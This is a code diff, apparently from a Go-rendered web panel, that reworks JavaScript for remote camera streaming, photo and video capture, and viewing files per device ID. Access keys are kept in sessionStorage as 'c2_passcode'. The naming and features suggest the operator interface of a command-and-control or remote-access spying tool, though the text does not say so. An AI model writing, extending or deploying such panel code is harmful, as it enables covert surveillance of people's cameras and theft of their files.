-    fetch('camera/stop', { method: 'POST' }).catch(() => {});
-    clearInterval(opticsInterval);
-    opticsInterval = null;
+  if (opticsStreamActive) {
+    opticsStreamActive = false;
+    fetch(getEndpointUrl('camera/stop'), { method: 'POST' }).catch(() => {});
     if (btn) {
       btn.innerText = 'START STREAM';
       btn.style.borderColor = 'var(--neon-green)';
@@ -1974,14 +2110,14 @@ function toggleOpticsStream() {
       statusEl.style.color = 'var(--danger)';
     }
   } else {
-    fetch('camera/start', { method: 'POST' }).catch(() => {});
+    opticsStreamActive = true;
+    fetch(getEndpointUrl('camera/start'), { method: 'POST' }).catch(() => {});
     if (btn) {
       btn.innerText = 'STOP STREAM';
       btn.style.borderColor = 'var(--danger)';
       btn.style.color = 'var(--danger)';
       btn.style.background = 'rgba(255, 49, 49, 0.12)';
     }
-    opticsInterval = setInterval(refreshOptics, 1500);
     refreshOptics();
     if (statusEl) {
       statusEl.innerText = 'STATUS: STREAM_STARTING...';
@@ -1996,7 +2132,7 @@ function snapOpticsPhoto() {
     statusEl.innerText = 'STATUS: CAPTURING_HIGH_RES_SNAP...';
     statusEl.style.color = 'var(--neon-cyan)';
   }
-  fetch('camera/photo')
+  fetch(getEndpointUrl('camera/photo'))
   .then(r => r.text())
   .then(data => {
     if (data && data.startsWith('data:image')) {
@@ -2023,9 +2159,9 @@ function recordOpticsVideo() {
     statusEl.innerText = 'STATUS: RECORDING_10S_VIDEO...';
     statusEl.style.color = 'var(--danger)';
   }
-  if (!opticsInterval) toggleOpticsStream();
+  if (!opticsStreamActive) toggleOpticsStream();
   setTimeout(() => {
-    if (opticsInterval) toggleOpticsStream();
+    if (opticsStreamActive) toggleOpticsStream();
     if (statusEl) {
       statusEl.innerText = 'STATUS: VIDEO_RECORDING_SAVED';
       statusEl.style.color = 'var(--neon-green)';
@@ -2034,7 +2170,7 @@ function recordOpticsVideo() {
 }
 </script>
 </body>
-</html>`, navHeader, vaultRows, key, deviceID, key, deviceID)
+</html>`, navHeader, vaultRows)
 }
 
 func renderFilesPage(targetDir string, key string) string {
@@ -2172,7 +2308,17 @@ function viewFile(encodedPath) {
   if (modal && body) {
     body.innerText = 'LOADING_FILE_CONTENT...';
     modal.style.display = 'flex';
-    fetch('files/view?file=' + encodedPath + '&key=' + encodeURIComponent('%s') + '&deviceId=' + encodeURIComponent('%s'))
+    const currentParams = new URLSearchParams(window.location.search);
+    let urlStr = 'files/view?file=' + encodedPath;
+    const storedKey = sessionStorage.getItem('c2_passcode');
+    if (currentParams.has('key')) {
+      urlStr += '&key=' + encodeURIComponent(currentParams.get('key'));
+    } else if (storedKey) {
+      urlStr += '&key=' + encodeURIComponent(storedKey);
+    }
+    if (currentParams.has('deviceId')) urlStr += '&deviceId=' + encodeURIComponent(currentParams.get('deviceId'));
+
+    fetch(urlStr)
     .then(r => r.text())
     .then(text => {
       body.innerText = text;
